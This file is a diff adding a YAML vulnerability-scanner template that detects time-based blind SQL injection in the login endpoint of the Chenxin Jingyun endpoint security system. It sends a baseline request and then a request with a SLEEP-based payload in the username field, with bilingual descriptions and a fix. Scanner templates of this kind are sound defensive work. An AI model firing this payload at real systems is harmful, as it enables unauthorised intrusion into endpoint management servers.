@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0525
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /api/user/login
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: captcha=&password=21232f297a57a5a743894a0e4a801fc3&username=admin
+    AdditionalParams: ""
+    Remark: 基线步骤：username 提交正常值，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /api/user/login
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: captcha=&password=21232f297a57a5a743894a0e4a801fc3&username=$inj
+    AdditionalParams: $inj=admin'and(select*from(select+sleep(3))a)='
+    Remark: 注入步骤：username 拼接 SLEEP 延时（$var 承载，仅延时探测）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 2500
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 辰信景云终端安全管理系统 login SQL注入（时间盲注）
+    Description: |-
+      辰信景云终端安全管理系统（云终端）的 /api/user/login 登录接口的 username 参数直接拼进
+      SQL（MySQL），未认证即可注入；password 字段为 md5("admin") 的固定占位值。
+      （**基线时间盲注**）：第 1 步基线 username=admin；第 2 步 username=admin'and(select*from
+      (select+sleep(3))a)='（自闭合引号形态）；注入趟耗时 ≥ 基线 + 2500ms 即判定。
+      已知边界：非 MySQL 后端漏报；登录接口有验证码时注入体可能被拦（漏报）；只做延时探测。
+    Solution: 升级辰信景云/云终端系统到官方修复版本；username 参数化查询；登录接口增加验证码与速率限制。
+    AffectedProducts: 辰信景云终端安全管理系统 / 云终端安全管理系统
+  en:
+    Name: Chenxin Jingyun Endpoint Security login SQL Injection (time-based blind)
+    Description: |-
+      The /api/user/login endpoint of the Chenxin Jingyun endpoint-security system (cloud terminal)
+      concatenates the username parameter into SQL (MySQL), injectable without authentication; the password field
+      carries a fixed md5("admin") placeholder.
+      Judgment basis (**baseline time-based blind**): step 1 baseline username=admin; step 2
+      username=admin'and(select*from(select+sleep(3))a)=' (self-closing quote form); an injected pass taking
+      ≥ baseline + 2500 ms confirms it.
+      Known limitations: non-MySQL backends miss; CAPTCHA-protected logins may block the payload (miss); delay
+      probing only.
+    Solution: Upgrade Chenxin Jingyun/cloud-terminal to the official fixed version; parameterize username; add CAPTCHA and rate limiting to login.
+    AffectedProducts: Chenxin Jingyun Endpoint Security Management System / Cloud Terminal Security System
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
